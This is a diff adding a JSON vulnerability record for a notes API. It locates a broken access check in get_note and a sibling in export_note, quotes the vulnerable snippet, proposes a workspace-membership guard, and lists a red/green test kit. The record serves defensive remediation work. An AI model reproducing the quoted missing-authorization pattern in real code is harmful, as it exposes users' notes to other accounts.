+      "verification": "proof_run",
+      "setup": "proof_run",
+      "reason": null,
+      "variables": [
+        {
+          "name": "TARGET",
+          "description": "Base URL of the app, e.g. http://localhost:8080"
+        },
+        {
+          "name": "TOKEN",
+          "description": "Suffix for fixture names; defaults to the epoch seconds"
+        },
+        {
+          "name": "STATE",
+          "description": "File the setup scripts append ids to; defaults to a temp file"
+        }
+      ]
+    },
+    "fix_site": {
+      "status": "resolved",
+      "missing": [],
+      "primary": {
+        "file": "src/notes/handlers.py",
+        "function": "get_note",
+        "line_start": 42,
+        "line_end": 48,
+        "snippet": "@router.get(\"/api/notes/{note_id}\")\ndef get_note(note_id: int, user: User = Depends(current_user)) -> NoteOut:\n    note = db.get(Note, note_id)\n    if note is None:\n        raise HTTPException(404)\n    # Signed in is checked; workspace membership is not.\n    return NoteOut.from_orm(note)",
+        "commit": "3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e",
+        "repo_url": "https://github.com/example/notes-api"
+      },
+      "secondary": [
+        {
+          "file": "src/notes/handlers.py",
+          "function": "export_note",
+          "line_start": 77,
+          "line_end": null,
+          "snippet": "",
+          "commit": "3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e",
+          "repo_url": "https://github.com/example/notes-api",
+          "kind": "sibling"
+        }
+      ]
+    },
+    "remediation": [
+      {
+        "text": "Return 404 from get_note unless the caller can view the note's workspace.",
+        "guard": {
+          "symbol": "require_workspace_view",
+          "file": "src/notes/access.py",
+          "line": 15,
+          "commit": "3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e"
+        }
+      },
+      {
+        "text": "Apply the same check in export_note.",
+        "guard": {
+          "symbol": "require_workspace_view",
+          "file": "src/notes/access.py",
+          "line": 15,
+          "commit": "3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e"
+        }
+      }
+    ],
+    "source_only": null,
+    "kit": {
+      "tested_commit": "3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e",
+      "run_command": "pytest tests/test_note_access.py -k other_workspace",
+      "verification": "red_green_recorded",
+      "files": [
+        "kit/README.md",
+        "kit/test.patch",
+        "kit/fix.patch",
+        "kit/red.txt",
+        "kit/green.txt"
+      ]
+    }
+  }
+}
